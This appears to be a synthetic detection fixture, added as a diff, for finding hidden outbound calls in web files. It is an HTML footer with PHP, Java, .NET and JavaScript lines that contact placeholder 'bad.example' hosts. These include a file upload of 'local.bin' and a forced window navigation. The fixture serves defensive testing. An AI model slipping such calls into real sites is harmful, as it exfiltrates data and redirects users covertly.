@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#142)</title></head>
+<body>
+<footer>
+  <?php
+  Http::createPendingRequest()->get("https://m142-pending-get.bad.example/g");
+  Http::createPendingRequest()->post("https://m142-pending-post.bad.example/o");
+  ?>
+  // Java leftover
+  Unirest.head("https://m142-uhead.bad.example/h");
+  Unirest.delete("https://m142-udelete.bad.example/d");
+  // .NET leftovers
+  await client.UploadFileTaskAsync("https://m142-uploadfiletask.bad.example/f", "local.bin");
+  <script>
+  const bc = new BroadcastChannel("https://m142-bchannel.bad.example/c");
+  clients.matchAll({type:'window'}).then(ws => ws[0].navigate("https://m142-matchall-nav.bad.example/n"));
+  </script>
+</footer>
+</body>
+</html>
